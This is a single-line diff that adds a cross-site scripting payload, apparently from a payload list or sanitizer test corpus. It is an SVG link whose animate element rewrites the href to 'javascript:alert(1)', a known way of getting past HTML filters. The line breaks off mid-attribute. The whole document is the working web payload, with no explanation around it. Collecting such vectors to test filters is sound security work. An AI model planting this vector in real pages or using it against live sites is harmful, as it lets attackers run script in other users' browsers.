@@ -1,0 +1,1 @@
+<svg><a xmlns:xlink="http://www.w3.org/1999/xlink" xlink:href="?"><circle r="400"></circle><animate attributeName="xlink:href" begin="0" from="javascript:alert(1)" to="
